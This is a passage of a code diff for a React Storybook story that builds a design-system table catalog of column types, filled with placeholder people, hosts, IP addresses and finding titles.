-    component: "FormatNumber notation='standard'",
-    width: [160, 160, 160],
-    growth: 'fixed',
-    align: 'right',
-    cells: values(
-      partOfWhole(2475, 2475),
-      partOfWhole(12_480, 120_000),
-      SINGLE,
-      EMPTY,
-      partOfWhole(0, 12),
-      partOfWhole(3, 5),
-      partOfWhole(1, 1),
-    ),
-  },
-  {
-    id: 'quantity',
-    name: 'Quantity with a unit',
-    component: 'FormatNumber unit',
-    width: [110, 140, 190],
-    growth: 'content',
-    cells: values(
-      <FormatNumber value={8} unit='recipients' />,
-      <FormatNumber value={1204} unit='endpoints' notation='standard' />,
-      SINGLE,
-      EMPTY,
-      <FormatNumber value={1} unit='recipient' />,
-      <FormatNumber value={0} unit='nodes' />,
-      <FormatNumber value={142} unit='endpoints' />,
-    ),
-  },
-  {
-    id: 'value-caption',
-    name: 'Value with a caption',
-    component: 'Text over Text',
-    width: [110, 140, 190],
-    growth: 'content',
-    cells: values(
-      captioned('100%', '1.5k of 1.5k'),
-      captioned('99.98%', '1,204,551 of 1,204,790'),
-      SINGLE,
-      EMPTY,
-      captioned('0%', '0 of 12'),
-      captioned('87%', '870 of 1k'),
-      captioned('12', 'of 48 nodes'),
-    ),
-  },
-  {
-    id: 'counter',
-    name: 'Counter badge',
-    component: 'NumericBadge',
-    width: [96, 96, 96],
-    growth: 'fixed',
-    cells: values(
-      <NumericBadge>4</NumericBadge>,
-      <NumericBadge>99+</NumericBadge>,
-      SINGLE,
-      EMPTY,
-      <NumericBadge>1</NumericBadge>,
-      <NumericBadge>12</NumericBadge>,
-      <NumericBadge>27</NumericBadge>,
-    ),
-  },
-  {
-    id: 'delta',
-    name: 'Change',
-    component: "Badge type='text-color'",
-    width: [110, 110, 110],
-    growth: 'fixed',
-    align: 'right',
-    cells: values(
-      delta('12%', 'up'),
-      delta('1,240%', 'up'),
-      SINGLE,
-      EMPTY,
-      delta('8%', 'down'),
-      delta('0%', 'flat'),
-      delta('3%', 'up'),
-    ),
-  },
-  {
-    id: 'trend',
-    name: 'Trend',
-    component: 'MetricSparkline',
-    width: [140, 140, 140],
-    growth: 'fixed',
-    cells: values(
-      trend([6, 10, 8, 15, 12, 18, 14, 20, 17]),
-      trend([4, 5, 4, 6, 21, 7, 5, 4, 5], 'negative'),
-      SINGLE,
-      EMPTY,
-      trend([12, 12, 12, 12, 12]),
-      trend([20, 17, 18, 13, 14, 9, 10, 5, 4]),
-      trend([4, 7, 6, 12, 11, 16, 15, 20, 21]),
-    ),
-  },
-  // Yes and no
-  {
-    id: 'boolean',
-    name: 'Fact, yes or no',
-    component: 'Text',
-    width: [96, 96, 96],
-    growth: 'fixed',
-    cells: values(muted('No'), muted('No'), SINGLE, EMPTY, text('Yes'), muted('No'), text('Yes')),
-  },
-  {
-    id: 'setting',
-    name: 'Setting (rare)',
-    component: 'Switch',
-    width: [96, 96, 96],
-    growth: 'fixed',
-    cells: values(
-      toggle(true),
-      toggle(true),
-      SINGLE,
-      ALWAYS,
-      toggle(false),
-      toggle(true),
-      toggle(false),
-    ),
-  },
-  // Actions
-  {
-    id: 'row-action',
-    name: 'Row button (rare)',
-    component: "Button size='small'",
-    width: [160, 160, 160],
-    growth: 'fixed',
-    cells: values(
-      <HStack gap={8}>
-        {rowButton('Attach')}
-        {rowButton('Delete')}
-      </HStack>,
-      <HStack gap={8}>
-        {rowButton('Approve')}
-        {rowButton('Decline')}
-      </HStack>,
-      SINGLE,
-      EMPTY,
-      rowButton('Retry'),
-      rowButton('Approve'),
-      rowButton('Attach'),
-    ),
-  },
-  {
-    id: 'action-link',
-    name: 'Action link (rare)',
-    component: 'Link',
-    width: [140, 180, 240],
-    growth: 'content',
-    cells: values(
-      <Link size='md' href='#acl'>
-        Manage in IP ACL
-      </Link>,
-      <Link size='md' href='#issue' className='block truncate'>
-        Open the related security issue
-      </Link>,
-      SINGLE,
-      EMPTY,
-      <Link size='md' href='#session'>
-        View session
-      </Link>,
-      <Link size='md' href='#send'>
-        Send now
-      </Link>,
-      <Link size='md' href='#docs'>
-        Docs
-      </Link>,
-    ),
-  },
-  // Text
-  {
-    id: 'description',
-    name: 'Description',
-    component: "Text color='secondary' truncate",
-    width: [200, 280, 420],
-    growth: 'grow',
-    cells: values(
-      <Text size='sm' color='secondary' truncate>
-        Blocks known scanners
-      </Text>,
-      <Text size='sm' color='secondary' truncate>
-        Applies to every request that reaches the checkout service from outside the corporate
-        network
-      </Text>,
-      SINGLE,
-      EMPTY,
-      <Text size='sm' color='secondary' truncate>
-        Legacy rule
-      </Text>,
-      <Text size='sm' color='secondary' truncate>
-        Created by import
-      </Text>,
-      <Text size='sm' color='secondary' truncate>
-        Temporary, remove after audit
-      </Text>,
-    ),
-  },
-  {
-    id: 'condition',
-    name: 'Condition, rule',
-    component: 'Text, operator in secondary',
-    width: [240, 320, 440],
-    growth: 'content',
-    cells: values(
-      condition('/attributes/memberOf', 'contains', 'CN=SecEng,OU=Groups'),
-      condition('/attributes/memberOf', 'contains', 'CN=SecEng,OU=Groups,DC=acme,DC=com'),
-      SINGLE,
-      EMPTY,
-      condition('email', 'ends with', '@example.com'),
-      condition('source IP', 'in', '10.0.0.0/8'),
-      condition('risk', 'is', 'High'),
-    ),
-  },
-];
 
 const GROWTH_LABEL: Record<Growth, string> = {
   fixed: 'fixed',
@@ -1966,85 +577,8 @@ const GROWTH_LABEL: Record<Growth, string> = {
   grow: 'grows',
 };
 
-const renderRowLabel = ({ row }: TableCellContext<CatalogRow, unknown>) => (
-  <VStack gap={0} align='stretch'>
-    <Text size='sm' color='secondary' truncate>
-      {row.original.label}
-    </Text>
-    {row.original.hint && (
-      <Text size='xs' color='secondary' truncate>
-        {row.original.hint}
-      </Text>
-    )}
-  </VStack>
-);
-
 /** Where a long component name may wrap: between the words of its name and after `=`. */
 const SOFT_BREAK = /(?<=[a-z])(?=[A-Z])|(?<==)/g;
-
-/** The two rows above the values: the component of the cell and the width of the column. */
-const renderSpec = (column: CatalogColumn, at: number) =>
-  at === -1 ? (
-    <Code size='s' color='secondary'>
-      {column.component.replace(SOFT_BREAK, '\u200b')}
-    </Code>
-  ) : (
-    <VStack gap={0} align='stretch'>
-      <Text size='sm'>
-        {column.growth === 'fixed' ? column.width[1] : column.width.join(' · ')}
-      </Text>
-      <Text size='xs' color='secondary'>
-        {GROWTH_LABEL[column.growth]}
-      </Text>
-    </VStack>
-  );
-
-const renderRowMenu = () => (
-  <DropdownMenu>
-    <DropdownMenuTrigger asChild>
-      <Button variant='ghost' color='neutral' size='small' aria-label='More'>
-        <Ellipsis />
-      </Button>
-    </DropdownMenuTrigger>
-    <DropdownMenuContent>
-      <DropdownMenuItem>
-        <DropdownMenuItemText>Edit</DropdownMenuItemText>
-      </DropdownMenuItem>
-      <DropdownMenuItem>
-        <DropdownMenuItemText>Duplicate</DropdownMenuItemText>
-      </DropdownMenuItem>
-    </DropdownMenuContent>
-  </DropdownMenu>
-);
-
-const CATALOG_COLUMNS: TableColumnDef<CatalogRow>[] = [
-  {
-    id: 'variation',
-    header: 'Value',
-    size: 180,
-    minSize: 180,
-    maxSize: 180,
-    enableSorting: false,
-    cell: renderRowLabel,
-  },
-  ...CATALOG.map(
-    (column): TableColumnDef<CatalogRow> => ({
-      id: column.id,
-      header: column.name,
-      size: column.width[1],
-      minSize: column.width[0],
-      maxSize: column.width[2],
-      enableSorting: false,
-      meta: {
-        align: column.align,
-        // The row menu belongs to the name: it shows on row hover and the name gives way.
-        ...(column.id === 'name' && { renderMenuAction: renderRowMenu }),
-      },
-      cell: ({ row }) =>
-        row.original.at < 0 ? renderSpec(column, row.original.at) : column.cells[row.original.at],
-    }),
-  ),
-];
 
 const CATALOG_PINNING = { left: ['variation'] };
 
@@ -2053,17 +587,2279 @@ const CATALOG_PINNING = { left: ['variation'] };
  * of value. The first rows name the component of the cell and the width of the column.
  * Scroll sideways.
  */
-export const Catalog: StoryFn = () => (
-  <Table
-    aria-label='Attribute catalog'
-    data={CATALOG_ROWS}
-    columns={CATALOG_COLUMNS}
-    getRowId={getId}
-    columnPinning={CATALOG_PINNING}
-    stretch={false}
-    data-testid='catalog-table'
-  />
-);
+export const Catalog: StoryFn = () => {
+  /** The "+N more" popover lists the items one a line. */
+  const renderMore = () => (
+    <OverflowListMore>
+      <OverflowListMoreTrigger />
+      <OverflowListMoreContent>
+        <OverflowListMoreItems className='flex-col items-start' />
+      </OverflowListMoreContent>
+    </OverflowListMore>
+  );
+
+  const renderTag = (label: string) => <Tag key={label}>{label}</Tag>;
+  const renderCve = (cve: string) => (
+    <Tag key={cve}>
+      <Bug />
+      {cve}
+    </Tag>
+  );
+  const renderCounted = ([label, count]: [string, number]) => (
+    <Tag key={label}>
+      {label}
+      <span className='text-text-secondary'>· {count}</span>
+    </Tag>
+  );
+  const renderAddress = (address: string) => (
+    <Ip key={address}>
+      <IpCountry code='US' />
+      <IpAddress>{address}</IpAddress>
+    </Ip>
+  );
+
+  const renderHost = (host: string) => (
+    <Code key={host} size='m'>
+      {host}
+    </Code>
+  );
+
+  const renderCountry = (code: 'NL' | 'DE' | 'BR' | 'JP' | 'AE') => (
+    <Country key={code} code={code}>
+      <CountryFlag />
+      <CountryName />
+    </Country>
+  );
+
+  const renderRowLabel = ({ row }: TableCellContext<CatalogRow, unknown>) => (
+    <VStack gap={0} align='stretch'>
+      <Text size='sm' color='secondary' truncate>
+        {row.original.label}
+      </Text>
+      {row.original.hint && (
+        <Text size='xs' color='secondary' truncate>
+          {row.original.hint}
+        </Text>
+      )}
+    </VStack>
+  );
+
+  /** The two rows above the values: the component of the cell and the width of the column. */
+  const renderSpec = (column: CatalogColumn, at: number) =>
+    at === -1 ? (
+      <Code size='s' color='secondary'>
+        {column.component.replace(SOFT_BREAK, '\u200b')}
+      </Code>
+    ) : (
+      <VStack gap={0} align='stretch'>
+        <Text size='sm'>
+          {column.growth === 'fixed' ? column.width[1] : column.width.join(' · ')}
+        </Text>
+        <Text size='xs' color='secondary'>
+          {GROWTH_LABEL[column.growth]}
+        </Text>
+      </VStack>
+    );
+
+  const renderRowMenu = () => (
+    <DropdownMenu>
+      <DropdownMenuTrigger asChild>
+        <Button variant='ghost' color='neutral' size='small' aria-label='More'>
+          <Ellipsis />
+        </Button>
+      </DropdownMenuTrigger>
+      <DropdownMenuContent>
+        <DropdownMenuItem>
+          <DropdownMenuItemText>Edit</DropdownMenuItemText>
+        </DropdownMenuItem>
+        <DropdownMenuItem>
+          <DropdownMenuItemText>Duplicate</DropdownMenuItemText>
+        </DropdownMenuItem>
+      </DropdownMenuContent>
+    </DropdownMenu>
+  );
+
+  const catalog: CatalogColumn[] = [
+    // Master cell
+    {
+      id: 'name',
+      name: 'Object name',
+      component: "Link type='table'",
+      width: [220, 320, 480],
+      growth: 'grow',
+      cells: values(
+        <VStack gap={0} align='stretch'>
+          <OverflowTooltip>
+            <OverflowTooltipTrigger asChild>
+              <Link type='table' size='md' href='#object' className='block truncate'>
+                SQL injection in /orders
+              </Link>
+            </OverflowTooltipTrigger>
+            <OverflowTooltipContent>SQL injection in /orders</OverflowTooltipContent>
+          </OverflowTooltip>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <OverflowTooltip>
+            <OverflowTooltipTrigger asChild>
+              <Link type='table' size='md' href='#object' className='block truncate'>
+                Server-side request forgery through the image import endpoint of the partner portal
+              </Link>
+            </OverflowTooltipTrigger>
+            <OverflowTooltipContent>
+              Server-side request forgery through the image import endpoint of the partner portal
+            </OverflowTooltipContent>
+          </OverflowTooltip>
+        </VStack>,
+        SINGLE,
+        ALWAYS,
+        <VStack gap={0} align='stretch'>
+          <OverflowTooltip>
+            <OverflowTooltipTrigger asChild>
+              <Link type='table' size='md' href='#object' className='block truncate'>
+                Checkout API
+              </Link>
+            </OverflowTooltipTrigger>
+            <OverflowTooltipContent>Checkout API</OverflowTooltipContent>
+          </OverflowTooltip>
+          <Text size='xs' color='secondary' truncate>
+            dep_8f2a91c41
+          </Text>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <OverflowTooltip>
+            <OverflowTooltipTrigger asChild>
+              <Link type='table' size='md' href='#object' className='block truncate'>
+                Log requests
+              </Link>
+            </OverflowTooltipTrigger>
+            <OverflowTooltipContent>Log requests</OverflowTooltipContent>
+          </OverflowTooltip>
+          <Text size='xs' color='secondary' truncate>
+            Lua · Organization
+          </Text>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <OverflowTooltip>
+            <OverflowTooltipTrigger asChild>
+              <Link type='table' size='md' href='#object' className='block truncate'>
+                Nightly scan
+              </Link>
+            </OverflowTooltipTrigger>
+            <OverflowTooltipContent>Nightly scan</OverflowTooltipContent>
+          </OverflowTooltip>
+          <Text size='xs' color='secondary' truncate>
+            Daily · 02:00 UTC
+          </Text>
+        </VStack>,
+      ),
+    },
+    {
+      id: 'endpoint',
+      name: 'Endpoint',
+      component: 'HttpMethod + Link',
+      width: [260, 360, 540],
+      growth: 'grow',
+      cells: values(
+        <VStack gap={0} align='stretch'>
+          <HStack gap={8}>
+            <HttpMethod method='GET' />
+            <Link type='table' size='md' href='#endpoint' className='block truncate'>
+              {'/api/v2/orders/{id}'}
+            </Link>
+          </HStack>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <HStack gap={8}>
+            <HttpMethod method='POST' />
+            <Link type='table' size='md' href='#endpoint' className='block truncate'>
+              {'/api/v2/customers/{customerId}/payment-methods/{methodId}/verify'}
+            </Link>
+          </HStack>
+        </VStack>,
+        SINGLE,
+        ALWAYS,
+        <VStack gap={0} align='stretch'>
+          <HStack gap={8}>
+            <HttpMethod method='GET' />
+            <Link type='table' size='md' href='#endpoint' className='block truncate'>
+              {'/api/v2/orders/{id}'}
+            </Link>
+          </HStack>
+          <Text size='xs' color='secondary' truncate>
+            shop.example.com
+          </Text>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <HStack gap={8}>
+            <HttpMethod method='PUT' />
+            <Link type='table' size='md' href='#endpoint' className='block truncate'>
+              /cart
+            </Link>
+          </HStack>
+          <Text size='xs' color='secondary' truncate>
+            shop.example.com
+          </Text>
+        </VStack>,
+        <VStack gap={0} align='stretch'>
+          <HStack gap={8}>
+            <HttpMethod method='DELETE' />
+            <Link type='table' size='md' href='#endpoint' className='block truncate'>
+              {'/users/{id}'}
+            </Link>
+          </HStack>
+          <Text size='xs' color='secondary' truncate>
+            admin.example.com
+          </Text>
+        </VStack>,
+      ),
+    },
+    {
+      id: 'user',
+      name: 'Person',
+      component: "Avatar size='sm'",
+      width: [200, 280, 420],
+      growth: 'grow',
+      cells: values(
+        <Avatar size='sm'>
+          <AvatarImage src={PHOTO} />
+          <AvatarFallback name='Alex Morgan' />
+          <AvatarContent>
+            <AvatarName>Alex Morgan</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm'>
+          <AvatarFallback name='Maximilian Alexander von Hohenberg-Schwarzenfeld' />
+          <AvatarContent>
+            <AvatarName>Maximilian Alexander von Hohenberg-Schwarzenfeld</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        SINGLE,
+        ALWAYS,
+        <Avatar size='sm'>
+          <AvatarFallback name='Dev Patel' />
+          <AvatarContent>
+            <AvatarName>Dev Patel</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm'>
+          <AvatarFallback name='Sara Lind' />
+          <AvatarContent>
+            <AvatarName>Sara Lind</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm'>
+          <AvatarFallback name='Omar Haddad' />
+          <AvatarContent>
+            <AvatarName>Omar Haddad</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+      ),
+    },
+    {
+      id: 'user-email',
+      name: 'Person with email',
+      component: "Avatar size='sm' + AvatarDescription",
+      width: [220, 280, 420],
+      growth: 'grow',
+      cells: values(
+        <Avatar size='sm' className='items-start'>
+          <AvatarImage src={PHOTO} />
+          <AvatarFallback name='Alex Morgan' />
+          <AvatarContent>
+            <AvatarName>Alex Morgan</AvatarName>
+            <AvatarDescription>alex.morgan@example.com</AvatarDescription>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm' className='items-start'>
+          <AvatarFallback name='Maximilian Alexander von Hohenberg-Schwarzenfeld' />
+          <AvatarContent>
+            <AvatarName>Maximilian Alexander von Hohenberg-Schwarzenfeld</AvatarName>
+            <AvatarDescription>
+              maximilian.von.hohenberg-schwarzenfeld@example.com
+            </AvatarDescription>
+          </AvatarContent>
+        </Avatar>,
+        SINGLE,
+        ALWAYS,
+        <Avatar size='sm' className='items-start'>
+          <AvatarFallback name='Dev Patel' />
+          <AvatarContent>
+            <AvatarName>Dev Patel</AvatarName>
+            <AvatarDescription>dev@example.com</AvatarDescription>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm' className='items-start'>
+          <AvatarFallback name='Sara Lind' />
+          <AvatarContent>
+            <AvatarName>Sara Lind</AvatarName>
+            <AvatarDescription>sara.lind@example.com</AvatarDescription>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm' className='items-start'>
+          <AvatarFallback name='Omar Haddad' />
+          <AvatarContent>
+            <AvatarName>Omar Haddad</AvatarName>
+            <AvatarDescription>omar@example.com</AvatarDescription>
+          </AvatarContent>
+        </Avatar>,
+      ),
+    },
+    {
+      id: 'integration',
+      name: 'Integration, channel',
+      component: 'Icon + Text over Text',
+      width: [220, 300, 440],
+      growth: 'grow',
+      cells: values(
+        <HStack gap={12} align='center'>
+          <Slack size='xl' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              Security alerts
+            </Text>
+            <Text size='xs' color='secondary' truncate>
+              Slack · #sec-alerts
+            </Text>
+          </VStack>
+        </HStack>,
+        <HStack gap={12} align='center'>
+          <Slack size='xl' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              Production incidents of the payments gateway in the EU region
+            </Text>
+            <Text size='xs' color='secondary' truncate>
+              Slack · #payments-gateway-eu-production-incidents
+            </Text>
+          </VStack>
+        </HStack>,
+        SINGLE,
+        ALWAYS,
+        <HStack gap={12} align='center'>
+          <Google size='xl' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              Google UXD staff
+            </Text>
+            <Text size='xs' color='secondary' truncate>
+              Google Workspace
+            </Text>
+          </VStack>
+        </HStack>,
+        <HStack gap={12} align='center'>
+          <Microsoft size='xl' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              New UXD
+            </Text>
+            <Text size='xs' color='secondary' truncate>
+              Microsoft Entra ID
+            </Text>
+          </VStack>
+        </HStack>,
+        <HStack gap={12} align='center'>
+          <Github size='xl' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              Release notes
+            </Text>
+            <Text size='xs' color='secondary' truncate>
+              GitHub · wallarm/design-system
+            </Text>
+          </VStack>
+        </HStack>,
+      ),
+    },
+    {
+      id: 'order',
+      name: 'Order number',
+      component: 'Text',
+      width: [64, 64, 64],
+      growth: 'fixed',
+      cells: values(
+        <Text size='sm' color='secondary'>
+          1
+        </Text>,
+        <Text size='sm' color='secondary'>
+          128
+        </Text>,
+        SINGLE,
+        ALWAYS,
+        <Text size='sm' color='secondary'>
+          2
+        </Text>,
+        <Text size='sm' color='secondary'>
+          3
+        </Text>,
+        <Text size='sm' color='secondary'>
+          4
+        </Text>,
+      ),
+    },
+    // People
+    {
+      id: 'email',
+      name: 'Email',
+      component: 'Text',
+      width: [180, 240, 320],
+      growth: 'content',
+      cells: values(
+        <Text size='sm' truncate>
+          anna.miller@example.com
+        </Text>,
+        <Text size='sm' truncate>
+          maximilian.von.hohenberg@subsidiary.example-holding.com
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' truncate>
+          dev@example.com
+        </Text>,
+        <Text size='sm' truncate>
+          sara.lind@example.com
+        </Text>,
+        <Text size='sm' truncate>
+          ci@example.com
+        </Text>,
+      ),
+    },
+    {
+      id: 'actor',
+      name: 'Created by, actor',
+      component: "Avatar size='sm'",
+      width: [140, 180, 240],
+      growth: 'content',
+      cells: values(
+        <Avatar size='sm'>
+          <AvatarImage src={PHOTO} />
+          <AvatarFallback name='Alex Morgan' />
+          <AvatarContent>
+            <AvatarName>Alex Morgan</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm'>
+          <AvatarFallback name='Maximilian von Hohenberg' />
+          <AvatarContent>
+            <AvatarName>Maximilian von Hohenberg</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Avatar size='sm'>
+          <AvatarFallback name='Dev Patel' />
+          <AvatarContent>
+            <AvatarName>Dev Patel</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        <Avatar size='sm'>
+          <AvatarFallback name='Sara Lind' />
+          <AvatarContent>
+            <AvatarName>Sara Lind</AvatarName>
+          </AvatarContent>
+        </Avatar>,
+        <Text size='sm' color='secondary'>
+          System
+        </Text>,
+      ),
+    },
+    {
+      id: 'roles',
+      name: 'Roles',
+      component: 'OverflowList of Tag',
+      width: [200, 256, 340],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Admin']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Read-only security analyst']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Admin', 'Analyst', 'Deploy', 'Billing', 'Viewer']}
+          itemRenderer={renderTag}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Analyst']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Deploy', 'Billing']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Global admin']}
+          itemRenderer={renderTag}
+        />,
+      ),
+    },
+    {
+      id: 'groups',
+      name: 'Groups',
+      component: 'OverflowList of Tag',
+      width: [200, 256, 340],
+      growth: 'content',
+      cells: values(
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Security team']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Platform reliability engineering']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Security team', 'SRE', 'Support', 'EU', 'Contractors', 'Everyone', 'On-call']}
+          itemRenderer={renderTag}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Contractors']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Support', 'EU']}
+          itemRenderer={renderTag}
+        />,
+        <OverflowList
+          className='gap-4'
+          overflowRenderer={renderMore}
+          items={['Everyone']}
+          itemRenderer={renderTag}
+        />,
+      ),
+    },
+    {
+      id: 'provider',
+      name: 'Provider, service',
+      component: 'Icon + Text',
+      width: [140, 180, 240],
+      growth: 'content',
+      cells: values(
+        <HStack gap={8} align='center'>
+          <Slack size='md' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              Slack
+            </Text>
+          </VStack>
+        </HStack>,
+        <HStack gap={8} align='center'>
+          <Microsoft size='md' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              Microsoft Entra ID
+            </Text>
+          </VStack>
+        </HStack>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <HStack gap={8} align='center'>
+          <Google size='md' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              Google
+            </Text>
+          </VStack>
+        </HStack>,
+        <HStack gap={8} align='center'>
+          <Github size='md' className='shrink-0' />
+          <VStack gap={2} align='stretch' className='min-w-0'>
+            <Text size='sm' truncate>
+              GitHub
+            </Text>
+          </VStack>
+        </HStack>,
+        <Text size='sm' truncate>
+          Password
+        </Text>,
+      ),
+    },
+    // Network
+    {
+      id: 'ip',
+      name: 'IP address',
+      component: 'Ip + IpCountry + IpAddress',
+      width: [120, 168, 220],
+      growth: 'content',
+      cells: values(
+        <Ip>
+          <IpCountry code='US' />
+          <IpAddress>203.0.113.7</IpAddress>
+        </Ip>,
+        <Ip>
+          <IpCountry code='JP' />
+          <IpAddress>2001:db8:85a3::8a2e:370:7334</IpAddress>
+        </Ip>,
+        <OverflowList
+          className='gap-8'
+          items={['203.0.113.7', '198.51.100.24', '192.0.2.55', '203.0.113.201']}
+          itemRenderer={renderAddress}
+          overflowRenderer={renderMore}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Ip>
+          <IpCountry code='DE' />
+          <IpAddress>198.51.100.24</IpAddress>
+        </Ip>,
+        <Ip>
+          <IpAddress>10.0.4.12</IpAddress>
+        </Ip>,
+        <Ip>
+          <IpAddress>198.51.100.0/24</IpAddress>
+        </Ip>,
+      ),
+    },
+    {
+      id: 'ip-provider',
+      name: 'IP with provider',
+      component: 'Ip + IpProvider',
+      width: [160, 220, 300],
+      growth: 'content',
+      cells: values(
+        <Ip>
+          <IpCountry code='US' />
+          <IpAddress>203.0.113.7</IpAddress>
+          <IpProvider>AWS</IpProvider>
+        </Ip>,
+        <Ip>
+          <IpCountry code='JP' />
+          <IpAddress>2001:db8:85a3::8a2e:370:7334</IpAddress>
+          <IpProvider>Azure</IpProvider>
+        </Ip>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Ip>
+          <IpCountry code='DE' />
+          <IpAddress>198.51.100.24</IpAddress>
+          <IpProvider>GCP</IpProvider>
+        </Ip>,
+        <Ip>
+          <IpCountry code='NL' />
+          <IpAddress>192.0.2.55</IpAddress>
+          <IpProvider>VPN</IpProvider>
+        </Ip>,
+        <Ip>
+          <IpCountry code='BR' />
+          <IpAddress>203.0.113.201</IpAddress>
+          <IpProvider>Tor</IpProvider>
+        </Ip>,
+      ),
+    },
+    {
+      id: 'ip-port',
+      name: 'IP with port',
+      component: 'Ip + IpPort',
+      width: [150, 200, 270],
+      growth: 'content',
+      cells: values(
+        <Ip>
+          <IpCountry code='US' />
+          <IpAddress>203.0.113.7</IpAddress>
+          <IpPort>:443</IpPort>
+        </Ip>,
+        <Ip>
+          <IpCountry code='JP' />
+          <IpAddress>2001:db8::7334</IpAddress>
+          <IpPort>:8443</IpPort>
+        </Ip>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Ip>
+          <IpCountry code='DE' />
+          <IpAddress>198.51.100.24</IpAddress>
+          <IpPort>:80</IpPort>
+        </Ip>,
+        <Ip>
+          <IpAddress>10.0.4.12</IpAddress>
+          <IpPort>:5432</IpPort>
+        </Ip>,
+        <Ip>
+          <IpCountry code='NL' />
+          <IpAddress>192.0.2.55</IpAddress>
+          <IpPort>:22</IpPort>
+        </Ip>,
+      ),
+    },
+    {
+      id: 'host',
+      name: 'Host, domain',
+      component: "Code size='m'",
+      width: [160, 240, 320],
+      growth: 'content',
+      cells: values(
+        <Code size='m' truncate>
+          api.example.com
+        </Code>,
+        <Code size='m' truncate>
+          payments-gateway.checkout.eu-west-1.internal.example.com
+        </Code>,
+        <OverflowList
+          className='gap-8'
+          items={['api.example.com', 'shop.example.com', 'admin.example.com', 'cdn.example.com']}
+          itemRenderer={renderHost}
+          overflowRenderer={renderMore}
+        />,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Code size='m' truncate>
+          shop.example.com
+        </Code>,
+        <Code size='m' truncate>
+          localhost:8080
+        </Code>,
+        <Code size='m' truncate>
+          *.example.com
+        </Code>,
+      ),
+    },
+    {
+      id: 'path',
+      name: 'Path, URI',
+      component: "Code size='m'",
+      width: [200, 280, 380],
+      growth: 'content',
+      cells: values(
+        <Code size='m' truncate>
+          /api/v2/orders/8812
+        </Code>,
+        <Code size='m' truncate>
+          /api/v2/customers/5521/payment-methods/9917/verify?source=mobile
+        </Code>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Code size='m' truncate>
+          /
+        </Code>,
+        <Code size='m' truncate>
+          /login
+        </Code>,
+        <Code size='m' truncate>
+          /graphql
+        </Code>,
+      ),
+    },
+    {
+      id: 'method',
+      name: 'HTTP method',
+      component: 'HttpMethod',
+      width: [96, 96, 96],
+      growth: 'fixed',
+      cells: values(
+        <HttpMethod method='GET' />,
+        <HttpMethod method='OPTIONS' />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <HttpMethod method='POST' />,
+        <HttpMethod method='PUT' />,
+        <HttpMethod method='DELETE' />,
+      ),
+    },
+    {
+      id: 'response-code',
+      name: 'Response code',
+      component: 'ResponseCode',
+      width: [96, 96, 96],
+      growth: 'fixed',
+      cells: values(
+        <ResponseCode code={200} />,
+        <ResponseCode code={204} />,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <ResponseCode code={301} />,
+        <ResponseCode code={404} />,
+        <ResponseCode code={500} />,
+      ),
+    },
+    {
+      id: 'protocol',
